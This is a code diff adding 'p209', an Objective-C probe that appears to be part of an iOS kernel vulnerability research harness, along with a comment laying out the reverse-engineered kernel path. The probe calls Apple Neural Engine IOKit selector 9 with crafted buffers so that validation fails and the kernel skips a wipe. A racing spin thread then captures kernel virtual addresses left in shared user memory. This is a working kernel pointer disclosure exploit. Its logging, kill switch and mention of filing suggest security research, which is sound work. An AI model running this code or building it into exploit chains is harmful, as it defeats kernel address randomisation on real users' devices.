@@ -37,6 +37,7 @@
 #import <signal.h>
 #import <pthread.h>
 #import <time.h>
+#import <sys/mman.h>
 
 #define P207_BUILD @"p207-uc-output-residue-v2-no-matching-cfrelease"
 
@@ -575,6 +576,187 @@ static uint64_t p208_ns_now(void) {
     p208_log(@"=== p208 done (conn closed cleanly via IOServiceClose, no sel43). hasKread=NO. ===");
     if (lfd >= 0) { close(lfd); g_p208_lfd = -1; }
     return [NSString stringWithContentsOfFile:lp encoding:NSUTF8StringEncoding error:nil] ?: @"p208 ran";
+}
+
+
+/* ============================================================================
+ * p209 — H16 ANE ProgramCreateInstance (table 0x8080980 sel 9, handler 0xfffffe0008d163f8)
+ * shared-struct kernel VA disclosure discriminator on 27.3 24C65 (unpatched 27.3.1 24C101 & 27.4b1:
+ * H16 ANE logic-identical across 24C65..27.4b1 per note 305).
+ *
+ * Static chain (AppleH16ANEInterface 24C65, Ghidra-verified):
+ *  - Table 0x8080980 row 9 (sin=0x20, sout=0): wrapper 0xfffffe0008d1c178 checks in[1]==0x1ac918 and
+ *    in[3]==0xe8 then tail-calls 0xfffffe0008d163f8(ClientDevice=[UC+0x10], in).
+ *  - createInstB maps in[0] (params, 0x1ac918B, flags 0x20003 COW) and in[2] (lVar2, 0xe8B, flags=3 NO COW)
+ *    via withAddressRange (0xfffffe000b3e75cc) and maps lVar2 with map(0) (shared user physical pages).
+ *  - It reads dataPtr=lVar2[0xd8] and size=lVar2[0xe0], maps dataPtr (flags=3, map(0)) to kernel VA uVar5,
+ *    and stores uVar5 and derived kernel VAs with plain stp into lVar2+0x18..+0x98 and lVar2+0xd8.
+ *  - Calls 0x8d16b1c -> 0x8c62c90; zeroing of lVar2 fields ONLY happens if return == 0.
+ *    Inside 0x8c62c90: ldr w8,[x25,#0x108] (numProcs): numProcs==0 fails validation -> uVar16=0xe00002c2
+ *    non-zero -> 0x8c62c90 returns non-zero -> createInstB SKIPS WIPE -> kernel VAs stay in user memory.
+ *  - Probe never creates a program or touches ANE firmware (fails before client lookup/program lookup).
+ * ========================================================================== */
+typedef int (*fn_p209_CallMethod)(uint32_t conn, uint32_t sel, const uint64_t *in, uint32_t inCnt,
+                                  const void *inStruct, size_t inStructSz, uint64_t *out, uint32_t *outCnt,
+                                  void *outStruct, size_t *outStructSz);
+
+static int g_p209_lfd = -1;
+static void p209_log(NSString *s) {
+    if (!s) return;
+    const char *c = s.UTF8String;
+    if (g_p209_lfd >= 0 && c) {
+        write(g_p209_lfd, c, strlen(c)); write(g_p209_lfd, "\n", 1);
+        fsync(g_p209_lfd); fcntl(g_p209_lfd, F_FULLFSYNC);
+    }
+}
+
+static volatile int g_p209_spin_stop = 0;
+static volatile uint64_t g_p209_spin_seen[32];
+static volatile uint32_t g_p209_spin_n = 0;
+static volatile uint64_t *g_p209_spin_ptr = NULL;
+
+static void *p209_spin_thread(void *arg) {
+    (void)arg;
+    volatile uint64_t *p = g_p209_spin_ptr;
+    if (!p) return NULL;
+    while (!g_p209_spin_stop) {
+        uint64_t a = p[3];   /* +0x18 */
+        uint64_t b = p[0x1b]; /* +0xd8 */
+        uint64_t c = p[0x13]; /* +0x98 */
+        if (((a & 0xffff000000000000ULL) == 0xffff000000000000ULL || (b & 0xffff000000000000ULL) == 0xffff000000000000ULL || (c & 0xffff000000000000ULL) == 0xffff000000000000ULL)) {
+            uint32_t idx = __sync_fetch_and_add(&g_p209_spin_n, 1);
+            if (idx < 32) {
+                g_p209_spin_seen[idx] = a;
+                if ((b & 0xffff000000000000ULL) == 0xffff000000000000ULL) g_p209_spin_seen[idx] = b;
+                if ((c & 0xffff000000000000ULL) == 0xffff000000000000ULL) g_p209_spin_seen[idx] = c;
+            }
+        }
+    }
+    return NULL;
+}
+
++ (NSString *)tapAneInstLeak {
+    NSString *docs = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject ?: @"/tmp";
+    NSString *lp = [docs stringByAppendingPathComponent:@"p209_ane_leak_log.txt"];
+    int lfd = open(lp.fileSystemRepresentation, O_CREAT | O_TRUNC | O_WRONLY, 0644);
+    g_p209_lfd = lfd;
+    { int dfd = open(docs.fileSystemRepresentation, O_RDONLY); if (dfd >= 0) { fsync(dfd); close(dfd); } }
+
+    NSFileManager *fm = [NSFileManager defaultManager];
+    BOOL killSw = [fm fileExistsAtPath:[docs stringByAppendingPathComponent:@"p209_noarm.txt"]];
+    p209_log([NSString stringWithFormat:@"=== p209 session %@ BUILD p209-ane-instptr-leak-v1 ===", LabLocalMilitaryNow() ?: @"?"]);
+    p209_log([NSString stringWithFormat:@"machine %@ os %@ killSw=%d hasKread=NO (non-destructive kernel pointer disclosure probe; fails numProcs check before program creation)", [LabDeviceProfile machine] ?: @"?", [LabDeviceProfile osversion] ?: @"?", (int)killSw]);
+    if (killSw) { p209_log(@"STOP kill switch p209_noarm.txt"); if (lfd >= 0) close(lfd); g_p209_lfd = -1; return @"p209 kill switch active"; }
+
+    void *hk = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit", RTLD_NOW);
+    if (!hk) { p209_log(@"STOP dlopen IOKit failed"); if (lfd >= 0) close(lfd); g_p209_lfd = -1; return @"p209: no IOKit"; }
+    fn_IOServiceOpen cOpen = (fn_IOServiceOpen)dlsym(hk, "IOServiceOpen");
+    fn_IOServiceClose cClose = (fn_IOServiceClose)dlsym(hk, "IOServiceClose");
+    fn_IOObjectRelease oRel = (fn_IOObjectRelease)dlsym(hk, "IOObjectRelease");
+    fn_IOServiceMatching mMatch = (fn_IOServiceMatching)dlsym(hk, "IOServiceMatching");
+    fn_IOServiceGetMatchingService getSvc = (fn_IOServiceGetMatchingService)dlsym(hk, "IOServiceGetMatchingService");
+    fn_p209_CallMethod callM = (fn_p209_CallMethod)dlsym(hk, "IOConnectCallMethod");
+    if (!cOpen || !cClose || !mMatch || !getSvc || !callM) { p209_log(@"STOP dlsym failed"); if (lfd >= 0) close(lfd); g_p209_lfd = -1; return @"p209: dlsym failed"; }
+
+    uint32_t svc = getSvc(0, mMatch("H1xANELoadBalancer"));
+    p209_log([NSString stringWithFormat:@"[svc] H1xANELoadBalancer service=0x%x", (unsigned)svc]);
+    if (!svc) { if (lfd >= 0) close(lfd); g_p209_lfd = -1; return @"p209: H1xANELoadBalancer not found"; }
+
+    /* Also note H11ANEIn open codes for reference (log-only). */
+    uint32_t svcIn = getSvc(0, mMatch("H11ANEIn"));
+    if (svcIn) {
+        for (uint32_t t = 0; t < 2; t++) {
+            uint32_t tc = 0; int kr = cOpen(svcIn, mach_task_self(), t, &tc);
+            p209_log([NSString stringWithFormat:@"[ref-open] H11ANEIn type=%u kr=0x%x", (unsigned)t, (unsigned)kr]);
+            if (kr == 0 && tc) cClose(tc);
+        }
+        if (oRel) oRel(svcIn);
+    }
+
+    int leaksFound = 0;
+    const uint32_t tryTypes[2] = {1, 4};
+    for (int ti = 0; ti < 2; ti++) {
+        uint32_t type = tryTypes[ti];
+        uint32_t conn = 0;
+        int krO = cOpen(svc, mach_task_self(), type, &conn);
+        p209_log([NSString stringWithFormat:@"[open] H1xANELoadBalancer type=%u kr=0x%x conn=0x%x", (unsigned)type, (unsigned)krO, (unsigned)conn]);
+        if (krO != 0 || !conn) continue;
+
+        /* sel 0 Device Open (0x88 -> 0x88 zeroed, proven kr=0 on type 1 by p109). */
+        uint8_t in88[0x88]; memset(in88, 0, sizeof in88);
+        uint8_t out88[0x88]; memset(out88, 0, sizeof out88);
+        size_t out88sz = sizeof out88;
+        uint64_t inS0[4] = {0,0,0,0}; uint32_t outSC = 0;
+        int kr0 = callM(conn, 0, inS0, 0, in88, sizeof in88, NULL, &outSC, out88, &out88sz);
+        p209_log([NSString stringWithFormat:@"[t%u] sel0 DeviceOpen kr=0x%x out88sz=%zu", (unsigned)type, (unsigned)kr0, out88sz]);
+
+        /* Control: sel 7 GetStatus (table 0x8080980 row7: sin=0 sout=0x80). */
+        uint8_t stOut[0x80]; memset(stOut, 0, sizeof stOut); size_t stSz = sizeof stOut;
+        int kr7 = callM(conn, 7, NULL, 0, NULL, 0, NULL, NULL, stOut, &stSz);
+        int nzSt = 0; for (int i = 0; i < 0x80; i++) if (stOut[i]) nzSt++;
+        p209_log([NSString stringWithFormat:@"[t%u] ctrl sel7 GetStatus kr=0x%x stSz=%zu nonzeroBytes=%d", (unsigned)type, (unsigned)kr7, stSz, nzSt]);
+
+        /* Leak test buffers: page-aligned via mmap. */
+        size_t paramsSz = 0x200000;
+        uint8_t *params = mmap(NULL, paramsSz, PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANON, -1, 0);
+        uint8_t *shOut = mmap(NULL, 0x4000, PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANON, -1, 0);
+        uint8_t *dataBuf = mmap(NULL, 0x4000, PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANON, -1, 0);
+        if (params == MAP_FAILED || shOut == MAP_FAILED || dataBuf == MAP_FAILED) {
+            p209_log(@"[mmap] FAILED — skipping leak test on this type");
+            cClose(conn); continue;
+        }
+        memset(params, 0, paramsSz);
+        memset(shOut, 0xAA, 0x4000);
+        memset(dataBuf, 0x11, 0x4000);
+        memcpy(params + 8, "p209leaktest", 12);
+        *(uint32_t *)(params + 0x108) = 0;   /* numProcs = 0 -> non-zero error in 0x8c62c90 before any lookup */
+
+        *(uint32_t *)(shOut + 0x48) = 0;    /* uVar7 countA = 0 */
+        *(uint32_t *)(shOut + 0x90) = 0;    /* uVar6 countB = 0 */
+        *(uint32_t *)(shOut + 0x94) = 0;    /* count94 = 0 -> required size 0 <= 0x4000 */
+        *(uint64_t *)(shOut + 0xd8) = (uint64_t)(uintptr_t)dataBuf;
+        *(uint64_t *)(shOut + 0xe0) = 0x4000;
+
+        uint64_t in32[4] = { (uint64_t)(uintptr_t)params, 0x1ac918ULL, (uint64_t)(uintptr_t)shOut, 0xe8ULL };
+
+        g_p209_spin_stop = 0; g_p209_spin_n = 0;
+        for (int i = 0; i < 32; i++) g_p209_spin_seen[i] = 0;
+        g_p209_spin_ptr = (volatile uint64_t *)shOut;
+        pthread_t th; int thOk = (pthread_create(&th, NULL, p209_spin_thread, NULL) == 0);
+
+        int kr9 = callM(conn, 9, NULL, 0, in32, 0x20, NULL, NULL, NULL, NULL);
+
+        if (thOk) { g_p209_spin_stop = 1; pthread_join(th, NULL); }
+        g_p209_spin_ptr = NULL;
+
+        p209_log([NSString stringWithFormat:@"[t%u] sel9 leak call kr=0x%x spinCaptured=%u", (unsigned)type, (unsigned)kr9, (unsigned)g_p209_spin_n]);
+        uint32_t kpPost = 0, kpSpin = 0;
+        NSMutableString *line = [NSMutableString stringWithString:[NSString stringWithFormat:@"[t%u] post-call non-0xAA qwords in shOut[0..0xe8):", (unsigned)type]];
+        for (int off = 0; off < 0xe8; off += 8) {
+            uint64_t v = *(uint64_t *)(shOut + off);
+            if (v != 0xaaaaaaaaaaaaaaaaULL) {
+                [line appendFormat:@" +0x%x=0x%llx", off, (unsigned long long)v];
+                if ((v & 0xffff000000000000ULL) == 0xffff000000000000ULL) kpPost++;
+            }
+        }
+        p209_log(line);
+        uint32_t lim = g_p209_spin_n < 32 ? g_p209_spin_n : 32;
+        for (uint32_t i = 0; i < lim; i++) if ((g_p209_spin_seen[i] & 0xffff000000000000ULL) == 0xffff000000000000ULL) kpSpin++;
+        p209_log([NSString stringWithFormat:@"[t%u] kernel-band ptrs: postCall=%u spinWindow=%u", (unsigned)type, kpPost, kpSpin]);
+        if (kpPost > 0 || kpSpin > 0) {
+            leaksFound++;
+            p209_log([NSString stringWithFormat:@"[t%u] *** KERNEL POINTER CANDIDATE LEAK DETECTED (leak-only, not kread; classify VA range before filing) ***", (unsigned)type]);
+        }
+
+        munmap(params, paramsSz); munmap(shOut, 0x4000); munmap(dataBuf, 0x4000);
+        /* Intentionally do NOT call DeviceClose sel1; close user client connection cleanly via IOServiceClose. */
+        cClose(conn);
+    }
+
+    if (oRel) oRel(svc);
+    p209_log([NSString stringWithFormat:@"=== p209 done leaksOnTypes=%d hasKread=NO. Log Documents/p209_ane_leak_log.txt ===", leaksFound]);
+    if (lfd >= 0) { close(lfd); g_p209_lfd = -1; }
+    return [NSString stringWithContentsOfFile:lp encoding:NSUTF8StringEncoding error:nil] ?: @"p209 ran";
 }
 
 @end
